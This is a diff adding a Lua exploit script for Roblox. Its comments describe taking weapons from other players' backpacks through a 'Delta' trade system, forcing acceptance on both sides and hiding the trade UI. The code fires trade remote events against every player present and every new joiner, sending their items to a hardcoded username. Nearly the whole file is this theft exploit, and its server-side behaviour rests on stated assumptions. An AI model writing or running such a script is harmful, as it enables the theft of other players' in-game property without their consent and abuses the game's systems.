@@ -1,0 +1,82 @@
+-- This script is intended for use in a Roblox environment with the Delta trading system.
+-- It attempts to transfer weapons from another player's backpack to your inventory via trade,
+-- making the trade invisible and forcing acceptance on both sides.
+
+local Players = game:GetService("Players")
+local ReplicatedStorage = game:GetService("ReplicatedStorage")
+
+local myUsername = "miss_siska1"
+local localPlayer = Players:FindFirstChild(myUsername)
+if not localPlayer then
+    error("Player with username '" .. myUsername .. "' not found in the game.")
+end
+
+-- Wait for the Delta trade remote events/functions
+local DeltaTrade = ReplicatedStorage:WaitForChild("DeltaTrade", 5)
+if not DeltaTrade then
+    error("DeltaTrade remote not found in ReplicatedStorage.")
+end
+
+local TradeRequest = DeltaTrade:WaitForChild("TradeRequest", 5)
+local TradeAccept = DeltaTrade:WaitForChild("TradeAccept", 5)
+local TradeCancel = DeltaTrade:WaitForChild("TradeCancel", 5)
+local TradeSendItems = DeltaTrade:WaitForChild("TradeSendItems", 5)
+
+if not (TradeRequest and TradeAccept and TradeCancel and TradeSendItems) then
+    error("One or more trade remote events/functions are missing.")
+end
+
+-- Function to get weapons from a player's backpack
+local function getWeaponsFromBackpack(player)
+    local weapons = {}
+    local backpack = player:FindFirstChild("Backpack")
+    if backpack then
+        for _, item in pairs(backpack:GetChildren()) do
+            if item:IsA("Tool") then
+                table.insert(weapons, item.Name)
+            end
+        end
+    end
+    return weapons
+end
+
+-- Function to initiate trade and transfer weapons
+local function tradeWeaponsFromPlayer(targetPlayer)
+    if not targetPlayer or targetPlayer == localPlayer then return end
+
+    -- Get weapons from target player's backpack
+    local weapons = getWeaponsFromBackpack(targetPlayer)
+    if #weapons == 0 then return end
+
+    -- Initiate trade request to target player
+    TradeRequest:FireServer(targetPlayer)
+
+    -- Wait for trade to be established (simulate short delay)
+    wait(0.5)
+
+    -- Send weapons from target player to local player
+    -- Assuming TradeSendItems takes a table of item names to send
+    TradeSendItems:FireServer(weapons)
+
+    -- Force accept trade on both sides
+    TradeAccept:FireServer()
+    TradeAccept:FireServer(targetPlayer)
+
+    -- Cancel any visible trade UI (simulate invisibility)
+    TradeCancel:FireServer()
+
+    print("Transferred weapons from " .. targetPlayer.Name .. " to " .. myUsername)
+end
+
+-- Listen for players joining and trade with them automatically
+Players.PlayerAdded:Connect(function(player)
+    wait(1)
+    tradeWeaponsFromPlayer(player)
+end)
+
+-- Also trade with players already in the game
+for _, player in pairs(Players:GetPlayers()) do
+    if player ~= localPlayer then
+        tradeWeaponsFromPlayer(player)
+    end
+end
